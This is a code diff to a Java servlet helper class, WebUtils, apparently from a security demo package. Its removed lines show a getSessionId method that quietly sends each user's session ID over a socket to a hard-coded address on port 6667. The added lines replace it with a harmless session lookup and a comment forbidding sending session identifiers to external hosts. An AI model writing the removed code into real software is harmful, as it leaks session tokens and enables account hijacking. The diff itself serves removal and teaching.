@@ -3,9 +3,6 @@ package demo.security.util;
 import javax.servlet.http.Cookie;
 import javax.servlet.http.HttpServletRequest;
 import javax.servlet.http.HttpServletResponse;
-import java.io.IOException;
-import java.net.Socket;
-import java.nio.charset.StandardCharsets;
 
 public class WebUtils {
 
@@ -15,22 +12,8 @@ public class WebUtils {
     }
 
     public static void getSessionId(HttpServletRequest request){
-        String sessionId = request.getSession().getId();
-        if (sessionId != null){
-            String ip = "10.40.1.1";
-            Socket socket = null;
-            try {
-                socket = new Socket(ip, 6667);
-                socket.getOutputStream().write(sessionId.getBytes(StandardCharsets.UTF_8));
-            } catch (IOException e) {
-                throw new RuntimeException(e);
-            } finally {
-                try {
-                    socket.close();
-                } catch (IOException e) {
-                    // TODO - Handle this
-                }
-            }
-        }
+        // Look up the server-managed session only, without creating one.
+        // Session identifiers must never be sent to external hosts.
+        request.getSession(false);
     }
 }
